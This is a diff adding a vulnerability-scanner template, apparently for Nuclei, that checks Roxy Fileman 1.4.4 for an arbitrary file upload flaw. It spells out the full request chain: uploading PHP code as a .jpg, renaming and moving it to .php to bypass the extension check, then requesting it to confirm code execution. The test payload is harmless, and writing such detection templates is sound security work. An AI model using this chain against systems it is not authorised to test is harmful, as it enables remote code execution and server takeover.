@@ -1,0 +1,110 @@
+id: roxyfileman-fileupload
+name: Roxy Fileman 1.4.4 - Arbitrary File Upload
+author: DhiyaneshDK
+severity: high
+description: Roxy Fileman 1.4.4 is susceptible to remote code execution via the FORBIDDEN_UPLOADS setting, which is checked when renaming an existing file to a new file extension. An attacker can bypass this check and rename already uploaded files to any extension using the move function, which does not perform any checks.
+tags:
+- misconfig
+- edb
+- roxy
+- fileman
+- rce
+- fileupload
+- intrusive
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/39963
+info:
+  cwe-id: CWE-434
+  cvss-score: 8.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H
+  imported-from: nuclei
+variables:
+  randstr: whiRy5lD0bsMa0nV
+requests:
+- raw:
+  - 'POST /php/upload.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: multipart/form-data; boundary=----WebKitFormBoundary6rbEqFAMRkE0RAB7
+
+
+    ------WebKitFormBoundary6rbEqFAMRkE0RAB7
+
+    Content-Disposition: form-data; name="action"
+
+
+    upload
+
+    ------WebKitFormBoundary6rbEqFAMRkE0RAB7
+
+    Content-Disposition: form-data; name="method"
+
+
+    ajax
+
+    ------WebKitFormBoundary6rbEqFAMRkE0RAB7
+
+    Content-Disposition: form-data; name="d"
+
+
+    /app/Uploads
+
+    ------WebKitFormBoundary6rbEqFAMRkE0RAB7
+
+    Content-Disposition: form-data; name="files[]"; filename="whiRy5lD0bsMa0nV.jpg"
+
+    Content-Type: image/jpeg
+
+
+    <?php
+
+    echo md5(''roxyfileman-fileupload'');unlink(__FILE__);
+
+    ?>
+
+
+    ------WebKitFormBoundary6rbEqFAMRkE0RAB7--'
+  - 'POST /php/renamefile.php?f=%2Fapp%2FUploads%2FwhiRy5lD0bsMa0nV.jpg&n=whiRy5lD0bsMa0nV.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+    X-Requested-With: XMLHttpRequest
+
+
+    f=%2Fapp%2FUploads%2FwhiRy5lD0bsMa0nV.jpg&n=whiRy5lD0bsMa0nV.php'
+  - 'POST /php/movefile.php?f=%2Fapp%2FUploads%2FwhiRy5lD0bsMa0nV.jpg&n=%2Fapp%2FUploads%2FwhiRy5lD0bsMa0nV.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+    X-Requested-With: XMLHttpRequest
+
+
+    f=%2Fapp%2FUploads%2FwhiRy5lD0bsMa0nV.jpg&n=%2Fapp%2FUploads%2FwhiRy5lD0bsMa0nV.php'
+  - 'GET /Uploads/whiRy5lD0bsMa0nV.php HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: true
+  max-redirects: 2
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:99acb46eabd01958e22fae1792e83ca9)
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
